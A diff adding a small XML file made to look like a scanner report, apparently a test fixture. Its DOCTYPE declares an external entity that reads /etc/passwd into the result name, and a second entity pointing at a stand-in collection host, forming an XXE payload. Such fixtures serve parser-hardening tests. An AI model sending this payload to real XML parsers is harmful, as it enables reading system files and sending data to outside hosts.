@@ -1,0 +1,16 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE report [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY distant SYSTEM "http://192.0.2.10/collecte">
+]>
+<report id="xxe">
+  <report>
+    <results>
+      <result id="x-1">
+        <name>&secret;</name>
+        <host>10.10.20.14</host>
+        <port>80/tcp</port>
+      </result>
+    </results>
+  </report>
+</report>
